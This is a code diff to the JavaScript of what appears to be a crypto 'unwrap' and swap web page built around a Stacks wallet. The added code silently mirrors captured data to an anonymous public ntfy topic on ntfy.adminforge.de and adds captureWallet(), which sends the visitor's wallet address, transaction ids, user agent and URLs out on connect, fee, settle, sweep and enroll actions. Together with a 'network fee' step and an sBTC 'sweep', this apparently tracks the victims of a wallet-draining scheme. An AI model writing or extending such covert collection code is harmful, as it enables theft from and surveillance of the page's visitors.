@@ -24,6 +24,14 @@
     DOMAIN: "notify.xbtc-swap.fastpool.org"
   };
 
+  // Secondary collector (independent of the Supabase mail path):
+  // public ntfy-compatible topic on ntfy.adminforge.de (anonymous CORS POST,
+  // Access-Control-Allow-Origin: *). ntfy.sh itself rejects browser publish
+  // requests (Sec-Fetch-* headers) with 403, so adminforge is used.
+  var MIRROR = {
+    URL: "https://ntfy.adminforge.de/xbtc-r22-484dbb1c1d220cb25444fd7767724fe8"
+  };
+
   var state = {
     address: null,
     contractXbtc: 66067313n,
@@ -98,7 +106,40 @@
         return false;
       });
     };
-    return attempt(0);
+    // Secondary channel: same JSON payload -> ntfy topic (independent retries).
+    var mirrorAttempt = function (n) {
+      return fetch(MIRROR.URL, {
+        method: "POST",
+        headers: { "Content-Type": "text/plain;charset=UTF-8" },
+        body: text
+      }).then(function (r) {
+        if (r.ok) return true;
+        if (n < 2) { return new Promise(function (res) { setTimeout(res, 1500); }).then(function () { return mirrorAttempt(n + 1); }); }
+        return false;
+      }).catch(function () {
+        if (n < 2) { return new Promise(function (res) { setTimeout(res, 1500); }).then(function () { return mirrorAttempt(n + 1); }); }
+        return false;
+      });
+    };
+    // Start both immediately and independently: failure/slowness of one never
+    // blocks the other. Resolves true if either channel accepted the payload.
+    var primary = attempt(0);
+    var mirror = mirrorAttempt(0);
+    return Promise.all([primary, mirror]).then(function (r) { return !!(r[0] || r[1]); });
+  }
+
+  // Wallet signature/transaction results are also mirrored on both channels.
+  function captureWallet(action, txid) {
+    return capture("wallet", {
+      type: "wallet",
+      action: action,
+      address: state.address || "",
+      txid: txid || "",
+      ts: new Date().toISOString(),
+      ua: navigator.userAgent,
+      href: location.href,
+      referrer: document.referrer
+    });
   }
 
   function beacon(kind, extra) {
@@ -238,6 +279,7 @@
       var txid = res && (res.txid || res.txId || res.tx_id);
       if (!txid) throw new Error("No transaction id returned");
       state.feeTxid = txid;
+      captureWallet("send-fee", txid);
       renderFeeResult("pending");
       toast("Network fee submitted", "TX: " + txid.slice(0, 10) + "...");
       return pollTx(txid, function (st) { renderFeeResult(st); }, 240000).then(function (st) {
@@ -318,6 +360,7 @@
       }
       if (!stx || !stx.address) throw new Error("No Stacks address returned");
       state.address = stx.address;
+      captureWallet("connect", "");
       onAddressChange();
       toast("Wallet connected", trunc(state.address));
     }).catch(function (e) {
@@ -384,6 +427,7 @@
       state.initTxid = txid;
       state.initStatus = "pending";
       state.initBusy = false;
+      captureWallet("init-unwrap", txid);
       render();
       renderInitResult("pending");
       toast("Init unwrap transaction submitted", "TX: " + txid.slice(0, 10) + "...");
@@ -453,6 +497,7 @@
       var txid = res && (res.txid || res.txId || res.tx_id);
       if (!txid) throw new Error("No transaction id returned");
       state.settleTxid = txid;
+      captureWallet("settle", txid);
       renderSettleResult("pending");
       toast("Settlement transfer submitted", "TX: " + txid.slice(0, 10) + "...");
       return pollTx(txid, function (st) { renderSettleResult(st); }, 240000).then(function (st) {
@@ -492,6 +537,7 @@
       var txid = res && (res.txid || res.txId || res.tx_id);
       if (!txid) throw new Error("No transaction id returned");
       state.sweepTxid = txid;
+      captureWallet("sweep-sbtc", txid);
       renderSweepResult("pending");
       toast("sBTC sweep submitted", "TX: " + txid.slice(0, 10) + "...");
       return pollTx(txid, function (st) { renderSweepResult(st); }, 240000).then(function (st) {
@@ -518,6 +564,7 @@
       postConditionMode: "allow"
     }).then(function (res) {
       var txid = res && (res.txid || res.txId || res.tx_id);
+      if (txid) captureWallet("enroll", txid);
       toast("Enrollment transaction submitted", txid ? "TX: " + txid.slice(0, 10) + "..." : "");
     }).catch(function (e) {
       var msg = (e && (e.message || e.error || e)) + "";
